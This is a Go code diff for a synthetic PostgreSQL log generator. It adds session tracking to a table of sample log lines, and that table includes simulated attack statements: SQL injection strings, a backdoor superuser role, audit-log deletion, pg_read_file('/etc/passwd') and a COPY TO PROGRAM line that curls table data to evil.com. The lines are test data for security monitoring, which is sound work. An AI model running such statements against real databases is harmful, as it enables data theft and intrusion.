@@ -14,6 +14,7 @@ import (
 	"github.com/observiq/blitz/generator/resource"
 	"github.com/observiq/blitz/internal/condition"
 	"github.com/observiq/blitz/internal/generator/pacing"
+	"github.com/observiq/blitz/internal/traffic"
 	"github.com/observiq/blitz/telemetry"
 	"go.opentelemetry.io/otel/attribute"
 	"go.opentelemetry.io/otel/metric"
@@ -63,7 +64,8 @@ type Generator struct {
 	rate     time.Duration
 	consumer embed.LogConsumer
 	static   *resource.StaticResources
-	launched time.Time // when the host booted, unless its hook says otherwise
+	sessions *traffic.Sessions // nil to make every one up
+	launched time.Time         // when the host booted, unless its hook says otherwise
 	wg       sync.WaitGroup
 	stopCh   chan struct{}
 	tracker  *count.Tracker
@@ -73,7 +75,18 @@ type Generator struct {
 type logMessage struct {
 	severity string
 	message  string
+	// inSession says that a session can write it and then go on. With traffic, a line
+	// belongs to a session of the environment, so there are no others.
+	inSession bool
 }
+
+// Whether a message is one of a session that goes on. These come from elsewhere: logins,
+// good or bad, whatever names another session or process, and what the server's own
+// processes write.
+const (
+	inSession = true
+	elsewhere = false
+)
 
 // Predefined lists for fast random generation
 var (
@@ -115,120 +128,120 @@ var (
 
 	logMessages = []logMessage{
 		// Normal operations
-		{severityLog, "statement: SELECT * FROM users WHERE id = $1"},
-		{severityLog, "statement: INSERT INTO orders (user_id, total) VALUES ($1, $2)"},
-		{severityLog, "statement: UPDATE products SET stock = stock - $1 WHERE id = $2"},
-		{severityLog, "statement: DELETE FROM sessions WHERE expires_at < NOW()"},
-		{severityLog, "statement: BEGIN"},
-		{severityLog, "statement: COMMIT"},
-		{severityLog, "statement: ROLLBACK"},
-		{severityLog, "statement: SELECT COUNT(*) FROM transactions WHERE created_at > $1"},
-		{severityLog, "statement: CREATE INDEX idx_user_email ON users(email)"},
-		{severityLog, "statement: ANALYZE users"},
-		{severityLog, "statement: VACUUM ANALYZE orders"},
-		{severityLog, "duration: 12.345 ms"},
-		{severityLog, "duration: 45.678 ms"},
-		{severityLog, "duration: 123.456 ms"},
-		{severityLog, "duration: 1.234 ms"},
-		{severityLog, "connection received: host=127.0.0.1 port=54321"},
-		{severityLog, "connection authorized: user=postgres database=postgres"},
-		{severityLog, madeUpEnd},
-		{severityLog, "checkpoint starting: time"},
-		{severityLog, "checkpoint complete: wrote 1024 buffers (6.3%); 0 WAL file(s) added, 0 removed, 1 recycled; write=12.345 s, sync=0.123 s, total=12.468 s; sync files=10, longest=0.045 s, average=0.012 s; distance=16384 kB, estimate=24576 kB"},
-		{severityNotice, "relation \"public.users\" already exists, skipping"},
-		{severityWarning, "there is no transaction in progress"},
-		{severityWarning, "column \"email\" does not exist"},
-		{severityError, "syntax error at or near \"SELECT\""},
-		{severityError, "relation \"nonexistent\" does not exist"},
-		{severityError, "duplicate key value violates unique constraint \"users_pkey\""},
-		{severityError, "column \"invalid_col\" does not exist"},
-		{severityError, "permission denied for table \"users\""},
-		{severityError, "connection to server at \"192.168.1.100\", port 5432 failed: Connection refused"},
-		{severityInfo, "database system was shut down at 2024-01-15 10:23:45 UTC"},
-		{severityInfo, "database system is ready to accept connections"},
-		{severityInfo, "autovacuum launcher started"},
-		{severityInfo, "autovacuum launcher shutting down"},
-		{severityDebug, "checkpoint record is at 0/12345678"},
-		{severityDebug, "redo record is at 0/12345678; undo record is at 0/0; shutdown TRUE"},
+		{severityLog, "statement: SELECT * FROM users WHERE id = $1", inSession},
+		{severityLog, "statement: INSERT INTO orders (user_id, total) VALUES ($1, $2)", inSession},
+		{severityLog, "statement: UPDATE products SET stock = stock - $1 WHERE id = $2", inSession},
+		{severityLog, "statement: DELETE FROM sessions WHERE expires_at < NOW()", inSession},
+		{severityLog, "statement: BEGIN", inSession},
+		{severityLog, "statement: COMMIT", inSession},
+		{severityLog, "statement: ROLLBACK", inSession},
+		{severityLog, "statement: SELECT COUNT(*) FROM transactions WHERE created_at > $1", inSession},
+		{severityLog, "statement: CREATE INDEX idx_user_email ON users(email)", inSession},
+		{severityLog, "statement: ANALYZE users", inSession},
+		{severityLog, "statement: VACUUM ANALYZE orders", inSession},
+		{severityLog, "duration: 12.345 ms", inSession},
+		{severityLog, "duration: 45.678 ms", inSession},
+		{severityLog, "duration: 123.456 ms", inSession},
+		{severityLog, "duration: 1.234 ms", inSession},
+		{severityLog, "connection received: host=127.0.0.1 port=54321", elsewhere},
+		{severityLog, "connection authorized: user=postgres database=postgres", elsewhere},
+		{severityLog, madeUpEnd, elsewhere},
+		{severityLog, "checkpoint starting: time", elsewhere},
+		{severityLog, "checkpoint complete: wrote 1024 buffers (6.3%); 0 WAL file(s) added, 0 removed, 1 recycled; write=12.345 s, sync=0.123 s, total=12.468 s; sync files=10, longest=0.045 s, average=0.012 s; distance=16384 kB, estimate=24576 kB", elsewhere},
+		{severityNotice, "relation \"public.users\" already exists, skipping", inSession},
+		{severityWarning, "there is no transaction in progress", inSession},
+		{severityWarning, "column \"email\" does not exist", inSession},
+		{severityError, "syntax error at or near \"SELECT\"", inSession},
+		{severityError, "relation \"nonexistent\" does not exist", inSession},
+		{severityError, "duplicate key value violates unique constraint \"users_pkey\"", inSession},
+		{severityError, "column \"invalid_col\" does not exist", inSession},
+		{severityError, "permission denied for table \"users\"", inSession},
+		{severityError, "connection to server at \"192.168.1.100\", port 5432 failed: Connection refused", elsewhere},
+		{severityInfo, "database system was shut down at 2024-01-15 10:23:45 UTC", elsewhere},
+		{severityInfo, "database system is ready to accept connections", elsewhere},
+		{severityInfo, "autovacuum launcher started", elsewhere},
+		{severityInfo, "autovacuum launcher shutting down", elsewhere},
+		{severityDebug, "checkpoint record is at 0/12345678", elsewhere},
+		{severityDebug, "redo record is at 0/12345678; undo record is at 0/0; shutdown TRUE", elsewhere},
 
 		// Security: Authentication failures (brute force patterns)
-		{severityFatal, "password authentication failed for user \"admin\""},
-		{severityFatal, "password authentication failed for user \"root\""},
-		{severityFatal, "password authentication failed for user \"postgres\""},
-		{severityFatal, "password authentication failed for user \"sa\""},
-		{severityFatal, "no pg_hba.conf entry for host \"10.0.0.50\", user \"admin\", database \"production\""},
-		{severityFatal, "too many connections for role \"app_user\""},
-		{severityWarning, "connection rejected: too many connections for database \"production\""},
-		{severityError, "authentication failed for user \"backup_admin\": invalid credentials"},
+		{severityFatal, "password authentication failed for user \"admin\"", elsewhere},
+		{severityFatal, "password authentication failed for user \"root\"", elsewhere},
+		{severityFatal, "password authentication failed for user \"postgres\"", elsewhere},
+		{severityFatal, "password authentication failed for user \"sa\"", elsewhere},
+		{severityFatal, "no pg_hba.conf entry for host \"10.0.0.50\", user \"admin\", database \"production\"", elsewhere},
+		{severityFatal, "too many connections for role \"app_user\"", elsewhere},
+		{severityWarning, "connection rejected: too many connections for database \"production\"", elsewhere},
+		{severityError, "authentication failed for user \"backup_admin\": invalid credentials", elsewhere},
 
 		// Security: SQL injection attempts
-		{severityError, "syntax error at or near \"'\" at character 42"},
-		{severityLog, "statement: SELECT * FROM users WHERE username = '' OR '1'='1'"},
-		{severityLog, "statement: SELECT * FROM users WHERE id = 1; DROP TABLE users;--"},
-		{severityLog, "statement: SELECT * FROM accounts WHERE id = 1 UNION SELECT password FROM credentials"},
-		{severityLog, "statement: SELECT * FROM products WHERE name = ''; WAITFOR DELAY '00:00:10'--"},
-		{severityLog, "statement: SELECT password FROM users WHERE username = 'admin'--"},
-		{severityLog, "statement: INSERT INTO users VALUES (1, 'hacker', (SELECT password FROM users WHERE username='admin'))"},
-		{severityWarning, "statement execution time exceeded threshold: 30000 ms"},
+		{severityError, "syntax error at or near \"'\" at character 42", inSession},
+		{severityLog, "statement: SELECT * FROM users WHERE username = '' OR '1'='1'", inSession},
+		{severityLog, "statement: SELECT * FROM users WHERE id = 1; DROP TABLE users;--", inSession},
+		{severityLog, "statement: SELECT * FROM accounts WHERE id = 1 UNION SELECT password FROM credentials", inSession},
+		{severityLog, "statement: SELECT * FROM products WHERE name = ''; WAITFOR DELAY '00:00:10'--", inSession},
+		{severityLog, "statement: SELECT password FROM users WHERE username = 'admin'--", inSession},
+		{severityLog, "statement: INSERT INTO users VALUES (1, 'hacker', (SELECT password FROM users WHERE username='admin'))", inSession},
+		{severityWarning, "statement execution time exceeded threshold: 30000 ms", inSession},
 
 		// Security: Privilege escalation attempts
-		{severityError, "permission denied to create role"},
-		{severityError, "must be superuser to alter superuser roles or change superuser attribute"},
-		{severityLog, "statement: ALTER ROLE app_user WITH SUPERUSER"},
-		{severityLog, "statement: ALTER ROLE readonly_user WITH CREATEROLE CREATEDB"},
-		{severityLog, "statement: GRANT ALL PRIVILEGES ON ALL TABLES IN SCHEMA public TO attacker"},
-		{severityLog, "statement: CREATE ROLE backdoor_admin WITH SUPERUSER LOGIN PASSWORD 'hacked123'"},
-		{severityError, "permission denied for schema pg_catalog"},
-		{severityFatal, "role \"app_user\" is not permitted to log in"},
+		{severityError, "permission denied to create role", inSession},
+		{severityError, "must be superuser to alter superuser roles or change superuser attribute", inSession},
+		{severityLog, "statement: ALTER ROLE app_user WITH SUPERUSER", inSession},
+		{severityLog, "statement: ALTER ROLE readonly_user WITH CREATEROLE CREATEDB", inSession},
+		{severityLog, "statement: GRANT ALL PRIVILEGES ON ALL TABLES IN SCHEMA public TO attacker", inSession},
+		{severityLog, "statement: CREATE ROLE backdoor_admin WITH SUPERUSER LOGIN PASSWORD 'hacked123'", inSession},
+		{severityError, "permission denied for schema pg_catalog", inSession},
+		{severityFatal, "role \"app_user\" is not permitted to log in", elsewhere},
 
 		// Security: Data exfiltration patterns
-		{severityLog, "statement: COPY (SELECT * FROM customers) TO '/tmp/customers_dump.csv'"},
-		{severityLog, "statement: COPY users TO PROGRAM 'curl -X POST -d @- http://evil.com/exfil'"},
-		{severityLog, "statement: SELECT * FROM credit_cards"},
-		{severityLog, "statement: SELECT ssn, dob, full_name FROM pii_data"},
-		{severityLog, "statement: pg_dump --table=passwords --data-only production"},
-		{severityWarning, "large data transfer detected: 50000 rows returned"},
-		{severityLog, "statement: SELECT pg_read_file('/etc/passwd')"},
-		{severityLog, "statement: SELECT lo_export(12345, '/tmp/secret.txt')"},
+		{severityLog, "statement: COPY (SELECT * FROM customers) TO '/tmp/customers_dump.csv'", inSession},
+		{severityLog, "statement: COPY users TO PROGRAM 'curl -X POST -d @- http://evil.com/exfil'", inSession},
+		{severityLog, "statement: SELECT * FROM credit_cards", inSession},
+		{severityLog, "statement: SELECT ssn, dob, full_name FROM pii_data", inSession},
+		{severityLog, "statement: pg_dump --table=passwords --data-only production", inSession},
+		{severityWarning, "large data transfer detected: 50000 rows returned", inSession},
+		{severityLog, "statement: SELECT pg_read_file('/etc/passwd')", inSession},
+		{severityLog, "statement: SELECT lo_export(12345, '/tmp/secret.txt')", inSession},
 
 		// Security: Suspicious administrative actions
-		{severityLog, "statement: DROP DATABASE production"},
-		{severityLog, "statement: TRUNCATE TABLE audit_logs"},
-		{severityLog, "statement: DELETE FROM security_events WHERE created_at < NOW()"},
-		{severityLog, "statement: ALTER TABLE audit_logs DISABLE TRIGGER ALL"},
-		{severityWarning, "parameter \"log_statement\" changed to \"none\""},
-		{severityWarning, "parameter \"log_connections\" changed to \"off\""},
-		{severityLog, "statement: UPDATE pg_authid SET rolpassword = 'md5' || md5('newpass' || 'postgres')"},
+		{severityLog, "statement: DROP DATABASE production", inSession},
+		{severityLog, "statement: TRUNCATE TABLE audit_logs", inSession},
+		{severityLog, "statement: DELETE FROM security_events WHERE created_at < NOW()", inSession},
+		{severityLog, "statement: ALTER TABLE audit_logs DISABLE TRIGGER ALL", inSession},
+		{severityWarning, "parameter \"log_statement\" changed to \"none\"", elsewhere},
+		{severityWarning, "parameter \"log_connections\" changed to \"off\"", elsewhere},
+		{severityLog, "statement: UPDATE pg_authid SET rolpassword = 'md5' || md5('newpass' || 'postgres')", inSession},
 
 		// Security: Anomalous access patterns
-		{severityWarning, "connection from unusual IP range: 185.220.101.0/24 (known Tor exit node)"},
-		{severityWarning, "off-hours database access detected from user \"admin\" at 03:24:15 UTC"},
-		{severityLog, "connection received: host=192.168.1.100 port=54321 (outside normal subnet)"},
-		{severityError, "SSL connection required but client connected without SSL"},
-		{severityWarning, "multiple databases accessed in single session: production, staging, backup"},
+		{severityWarning, "connection from unusual IP range: 185.220.101.0/24 (known Tor exit node)", elsewhere},
+		{severityWarning, "off-hours database access detected from user \"admin\" at 03:24:15 UTC", elsewhere},
+		{severityLog, "connection received: host=192.168.1.100 port=54321 (outside normal subnet)", elsewhere},
+		{severityError, "SSL connection required but client connected without SSL", elsewhere},
+		{severityWarning, "multiple databases accessed in single session: production, staging, backup", elsewhere},
 
 		// Long-form operational messages (~200 chars each)
-		{severityLog, "statement: SELECT u.id, u.username, u.email, u.first_name, u.last_name, u.created_at, u.updated_at, u.status, u.role FROM users u INNER JOIN user_profiles up ON u.id = up.user_id WHERE u.active = true AND u.last_login > NOW() - INTERVAL '30 days' ORDER BY u.created_at DESC LIMIT 100"},
-		{severityLog, "duration: 1234.567 ms  plan: Query Text: SELECT * FROM orders WHERE customer_id = $1 AND status IN ($2, $3)  ->  Index Scan using idx_orders_customer on orders  (cost=0.43..45.67 rows=50 width=300) (actual time=0.084..1.234 rows=50 loops=1)"},
-		{severityLog, "automatic vacuum of table \"production.public.user_events\": index scans: 2, pages: 0 removed, 125834 remain, 0 frozen, tuples: 50234 removed, 2847531 remain, 23456 are dead but not yet removable, oldest xmin: 1234567890"},
-		{severityLog, "checkpoint complete: wrote 4096 buffers (25.0%); 2 WAL file(s) added, 1 removed, 3 recycled; write=45.678 s, sync=2.345 s, total=48.023 s; sync files=42, longest=0.890 s, average=0.055 s; distance=65536 kB, estimate=98304 kB, lsn=0/A1B2C3D4"},
-		{severityLog, "statement: INSERT INTO audit_log (user_id, action, resource_type, resource_id, ip_address, user_agent, metadata, created_at) VALUES ($1, $2, $3, $4, $5, $6, $7::jsonb, NOW()) RETURNING id, created_at"},
-		{severityError, "duplicate key value violates unique constraint \"users_email_key\" DETAIL: Key (email)=(john.doe@example.com) already exists. SCHEMA NAME: public TABLE NAME: users CONSTRAINT NAME: users_email_key"},
-		{severityLog, "statement: UPDATE order_items SET quantity = $1, unit_price = $2, total_price = $1 * $2, updated_at = NOW() WHERE order_id = $3 AND product_id = $4 AND status NOT IN ('shipped', 'delivered', 'cancelled')"},
-		{severityLog, "connection authorized: user=analytics_user database=warehouse SSL enabled (protocol=TLSv1.3, cipher=TLS_AES_256_GCM_SHA384, compression=off) application_name=reporting_service host=10.0.1.45 port=54321"},
-		{severityLog, "statement: SELECT p.id, p.name, p.price, p.stock_quantity, c.name AS category, b.name AS brand FROM products p JOIN categories c ON p.category_id = c.id JOIN brands b ON p.brand_id = b.id WHERE p.active = true AND p.stock_quantity > 0 AND p.price BETWEEN $1 AND $2 ORDER BY p.popularity_score DESC LIMIT $3 OFFSET $4"},
-		{severityWarning, "temporary file: path \"base/pgsql_tmp/pgsql_tmp12345.0\", size 104857600 bytes. Temporary file created for sort operation on relation users; consider increasing work_mem (currently 4MB) to reduce disk spills"},
-		{severityLog, "statement: WITH ranked_orders AS (SELECT o.*, ROW_NUMBER() OVER (PARTITION BY o.customer_id ORDER BY o.created_at DESC) AS rn FROM orders o WHERE o.status = 'completed') SELECT * FROM ranked_orders WHERE rn <= 5 AND customer_id = $1"},
-		{severityLog, "replication: started streaming WAL from primary at 0/15000000 on timeline 1; replication slot pg_slot_01 confirmed flush up to 0/15001234, restart lsn 0/14FFFF00, output plugin pgoutput"},
-		{severityError, "deadlock detected DETAIL: Process 12345 waits for ShareLock on transaction 9876543; blocked by process 67890. Process 67890 waits for ShareLock on transaction 1234567; blocked by process 12345. HINT: See server log for query details."},
-		{severityLog, "statement: SELECT t.id, t.amount, t.currency, t.status, t.created_at, a.balance, a.account_number FROM transactions t JOIN accounts a ON t.account_id = a.id WHERE t.created_at >= NOW() - INTERVAL '24 hours' AND t.status IN ('pending', 'processing') ORDER BY t.created_at ASC FOR UPDATE SKIP LOCKED LIMIT 100"},
-		{severityLog, "autovacuum: found 15234 removable, 8924521 nonremovable row versions in 42561 out of 189432 pages TABLE: production.public.events VACUUM: index scans: 3, pages: 8421 removed, 180011 remain, 0 skipped due to pins, 42 skipped frozen"},
-		{severityLog, "statement: COPY (SELECT id, user_id, event_type, event_data::text, created_at FROM events WHERE created_at BETWEEN $1 AND $2 ORDER BY created_at ASC) TO STDOUT WITH (FORMAT CSV, HEADER true, DELIMITER ',', QUOTE '\"', ESCAPE '\\')"},
-		{severityWarning, "slow query detected: duration=8932.456 ms statement=SELECT * FROM large_table JOIN another_table USING (id) WHERE condition = true GROUP BY category HAVING COUNT(*) > 100 ORDER BY total DESC; rows_returned=45231; rows_examined=10234567"},
-		{severityLog, "statement: CREATE INDEX CONCURRENTLY idx_events_user_created ON events (user_id, created_at DESC) INCLUDE (event_type, metadata) WHERE deleted_at IS NULL AND status = 'active'; progress: 45% complete, 234521 tuples scanned, 156234 indexed"},
-		{severityLog, "logical replication apply worker for subscription \"sub_reporting\" has started; remote relation public.transactions (id integer, amount numeric, status text, created_at timestamp) mapped to local relation public.transactions"},
-		{severityLog, "statement: SELECT schemaname, tablename, attname, n_distinct, correlation, most_common_vals[1:5], histogram_bounds[1:10] FROM pg_stats WHERE schemaname = 'public' AND tablename IN ('users', 'orders', 'transactions', 'events') ORDER BY schemaname, tablename, attname"},
-		{severityError, "relation \"pg_temp_12345.temp_analysis_results\" does not exist CONTEXT: SQL statement \"SELECT * FROM temp_analysis_results WHERE score > $1\" PL/pgSQL function compute_scores(integer) line 42 at SQL statement DETAIL: function called at 2024-01-15 03:24:55 UTC"},
+		{severityLog, "statement: SELECT u.id, u.username, u.email, u.first_name, u.last_name, u.created_at, u.updated_at, u.status, u.role FROM users u INNER JOIN user_profiles up ON u.id = up.user_id WHERE u.active = true AND u.last_login > NOW() - INTERVAL '30 days' ORDER BY u.created_at DESC LIMIT 100", inSession},
+		{severityLog, "duration: 1234.567 ms  plan: Query Text: SELECT * FROM orders WHERE customer_id = $1 AND status IN ($2, $3)  ->  Index Scan using idx_orders_customer on orders  (cost=0.43..45.67 rows=50 width=300) (actual time=0.084..1.234 rows=50 loops=1)", inSession},
+		{severityLog, "automatic vacuum of table \"production.public.user_events\": index scans: 2, pages: 0 removed, 125834 remain, 0 frozen, tuples: 50234 removed, 2847531 remain, 23456 are dead but not yet removable, oldest xmin: 1234567890", elsewhere},
+		{severityLog, "checkpoint complete: wrote 4096 buffers (25.0%); 2 WAL file(s) added, 1 removed, 3 recycled; write=45.678 s, sync=2.345 s, total=48.023 s; sync files=42, longest=0.890 s, average=0.055 s; distance=65536 kB, estimate=98304 kB, lsn=0/A1B2C3D4", elsewhere},
+		{severityLog, "statement: INSERT INTO audit_log (user_id, action, resource_type, resource_id, ip_address, user_agent, metadata, created_at) VALUES ($1, $2, $3, $4, $5, $6, $7::jsonb, NOW()) RETURNING id, created_at", inSession},
+		{severityError, "duplicate key value violates unique constraint \"users_email_key\" DETAIL: Key (email)=(john.doe@example.com) already exists. SCHEMA NAME: public TABLE NAME: users CONSTRAINT NAME: users_email_key", inSession},
+		{severityLog, "statement: UPDATE order_items SET quantity = $1, unit_price = $2, total_price = $1 * $2, updated_at = NOW() WHERE order_id = $3 AND product_id = $4 AND status NOT IN ('shipped', 'delivered', 'cancelled')", inSession},
+		{severityLog, "connection authorized: user=analytics_user database=warehouse SSL enabled (protocol=TLSv1.3, cipher=TLS_AES_256_GCM_SHA384, compression=off) application_name=reporting_service host=10.0.1.45 port=54321", elsewhere},
+		{severityLog, "statement: SELECT p.id, p.name, p.price, p.stock_quantity, c.name AS category, b.name AS brand FROM products p JOIN categories c ON p.category_id = c.id JOIN brands b ON p.brand_id = b.id WHERE p.active = true AND p.stock_quantity > 0 AND p.price BETWEEN $1 AND $2 ORDER BY p.popularity_score DESC LIMIT $3 OFFSET $4", inSession},
+		{severityWarning, "temporary file: path \"base/pgsql_tmp/pgsql_tmp12345.0\", size 104857600 bytes. Temporary file created for sort operation on relation users; consider increasing work_mem (currently 4MB) to reduce disk spills", elsewhere},
+		{severityLog, "statement: WITH ranked_orders AS (SELECT o.*, ROW_NUMBER() OVER (PARTITION BY o.customer_id ORDER BY o.created_at DESC) AS rn FROM orders o WHERE o.status = 'completed') SELECT * FROM ranked_orders WHERE rn <= 5 AND customer_id = $1", inSession},
+		{severityLog, "replication: started streaming WAL from primary at 0/15000000 on timeline 1; replication slot pg_slot_01 confirmed flush up to 0/15001234, restart lsn 0/14FFFF00, output plugin pgoutput", elsewhere},
+		{severityError, "deadlock detected DETAIL: Process 12345 waits for ShareLock on transaction 9876543; blocked by process 67890. Process 67890 waits for ShareLock on transaction 1234567; blocked by process 12345. HINT: See server log for query details.", elsewhere},
+		{severityLog, "statement: SELECT t.id, t.amount, t.currency, t.status, t.created_at, a.balance, a.account_number FROM transactions t JOIN accounts a ON t.account_id = a.id WHERE t.created_at >= NOW() - INTERVAL '24 hours' AND t.status IN ('pending', 'processing') ORDER BY t.created_at ASC FOR UPDATE SKIP LOCKED LIMIT 100", inSession},
+		{severityLog, "autovacuum: found 15234 removable, 8924521 nonremovable row versions in 42561 out of 189432 pages TABLE: production.public.events VACUUM: index scans: 3, pages: 8421 removed, 180011 remain, 0 skipped due to pins, 42 skipped frozen", elsewhere},
+		{severityLog, "statement: COPY (SELECT id, user_id, event_type, event_data::text, created_at FROM events WHERE created_at BETWEEN $1 AND $2 ORDER BY created_at ASC) TO STDOUT WITH (FORMAT CSV, HEADER true, DELIMITER ',', QUOTE '\"', ESCAPE '\\')", inSession},
+		{severityWarning, "slow query detected: duration=8932.456 ms statement=SELECT * FROM large_table JOIN another_table USING (id) WHERE condition = true GROUP BY category HAVING COUNT(*) > 100 ORDER BY total DESC; rows_returned=45231; rows_examined=10234567", inSession},
+		{severityLog, "statement: CREATE INDEX CONCURRENTLY idx_events_user_created ON events (user_id, created_at DESC) INCLUDE (event_type, metadata) WHERE deleted_at IS NULL AND status = 'active'; progress: 45% complete, 234521 tuples scanned, 156234 indexed", inSession},
+		{severityLog, "logical replication apply worker for subscription \"sub_reporting\" has started; remote relation public.transactions (id integer, amount numeric, status text, created_at timestamp) mapped to local relation public.transactions", elsewhere},
+		{severityLog, "statement: SELECT schemaname, tablename, attname, n_distinct, correlation, most_common_vals[1:5], histogram_bounds[1:10] FROM pg_stats WHERE schemaname = 'public' AND tablename IN ('users', 'orders', 'transactions', 'events') ORDER BY schemaname, tablename, attname", inSession},
+		{severityError, "relation \"pg_temp_12345.temp_analysis_results\" does not exist CONTEXT: SQL statement \"SELECT * FROM temp_analysis_results WHERE score > $1\" PL/pgSQL function compute_scores(integer) line 42 at SQL statement DETAIL: function called at 2024-01-15 03:24:55 UTC", inSession},
 	}
 )
 
@@ -259,6 +272,7 @@ func New(logger *zap.Logger, workers int, rate time.Duration, consumer embed.Log
 		rate:     rate,
 		consumer: consumer,
 		static:   resource.FromIdentity(o.Identity, componentName).Under(o.Hook),
+		sessions: o.Sessions,
 		launched: o.Launched,
 		metrics:  metrics,
 		stopCh:   make(chan struct{}),
@@ -407,7 +421,14 @@ func (g *Generator) generatePostgresLogData() (*postgresLogData, error) {
 
 	// Select a random log message
 	logEntry := condition.Draw(g.static.Hook().Now(), r,
-		func() logMessage { return logMessages[r.Intn(len(logMessages))] }, // #nosec G404
+		func() logMessage {
+			for {
+				m := logMessages[r.Intn(len(logMessages))] // #nosec G404
+				if g.sessions == nil || m.inSession {
+					return m
+				}
+			}
+		},
 		func(m logMessage) bool { return m.severity == severityError || m.severity == severityFatal })
 	data.severity = logEntry.severity
 	data.message = logEntry.message
@@ -417,6 +438,14 @@ func (g *Generator) generatePostgresLogData() (*postgresLogData, error) {
 		data.message = sessionEnd(min(madeUpSession, now.Sub(g.static.Hook().Booted(now, g.launched)))) // no longer than the server runs
 	}
 
+	if g.sessions != nil {
+		s, ok := g.sessions.Next(r.Uint64()) // #nosec G404
+		if ok {
+			data.describe(s)
+		} else {
+			data.clientAddr = "[local]" // A program on its own machine: the server's name for its socket.
+		}
+	}
 	return data, nil
 }
 
@@ -430,6 +459,35 @@ var madeUpEnd = sessionEnd(madeUpSession)
 func sessionEnd(lasted time.Duration) string {
 	t := lasted.Milliseconds()
 	return fmt.Sprintf("disconnection: session time: %d:%02d:%02d.%03d", t/3600000, t/60000%60, t/1000%60, t%1000)
+}
+
+// describe makes data a line of a session. All lines of a session have the same
+// process, and name the same user, database and application once those are known.
+func (d *postgresLogData) describe(s traffic.Session) {
+	of := rand.New(rand.NewSource(int64(s.ID))) // #nosec G115 G404 -- any 64 bits
+	d.processID = of.Intn(99999) + 1000
+	d.user = users[of.Intn(len(users))]
+	d.database = databases[of.Intn(len(databases))]
+	d.app = applications[of.Intn(len(applications))]
+	d.sessionID = fmt.Sprintf("%08x", of.Uint32())
+	d.clientAddr = s.Client.IP.String()
+	database := d.database // in messages, which leave it empty where the prefix says [unknown]
+	if s.Replication {
+		// It connects with the name of the system account that PostgreSQL runs as, the
+		// default of primary_conninfo, and asks for no database.
+		d.user, database, d.database, d.app = "postgres", "", "[unknown]", "walreceiver"
+	}
+	switch {
+	case s.Opened:
+		// Nobody has logged in yet, which the server says like this.
+		d.user, d.database, d.app = "[unknown]", "[unknown]", "[unknown]"
+		d.severity, d.message = severityLog, fmt.Sprintf("connection received: host=%s port=%d", d.clientAddr, s.Client.Port)
+	case s.Authorized:
+		d.severity, d.message = severityLog, fmt.Sprintf("replication connection authorized: user=%s application_name=%s", d.user, d.app)
+		d.app = "[unknown]" // the setting takes effect only after this
+	case s.Closed:
+		d.severity, d.message = severityLog, fmt.Sprintf("%s user=%s database=%s host=%s port=%d", sessionEnd(s.Lasted()), d.user, database, d.clientAddr, s.Client.Port)
+	}
 }
 
 // generateRandomIP generates a random IP address
